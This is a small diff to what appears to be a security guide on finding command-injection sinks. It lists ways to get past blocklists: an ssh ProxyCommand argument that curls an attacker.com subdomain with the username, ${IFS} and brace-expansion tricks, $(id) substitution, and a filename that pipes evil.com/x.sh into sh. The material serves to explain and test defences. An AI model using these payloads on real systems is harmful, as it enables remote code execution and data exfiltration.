@@ -55,7 +55,8 @@ grep -rE 'ffmpeg|pdflatex|wkhtmltopdf|convert|pandoc' /workspace/src
 
 Even when developers "sanitize" via blocklists:
 
-- **Argument injection** (the -oProxyCommand trick) — passing `-oProxyCommand=curl $(whoami).attacker.com` to ssh-based sinks
+- **Argument injection** (the -oProxyCommand trick) — passing
+  `-oProxyCommand=curl $(whoami).attacker.com` to ssh-based sinks
 - **Space replacement** — `${IFS}`, `{ls,-la}` (brace expansion)
 - **Backtick/dollar-paren** — `$(id)`, `` `id` ``
 - **Command substitution in filename** — `$(curl evil.com/x.sh | sh).jpg`
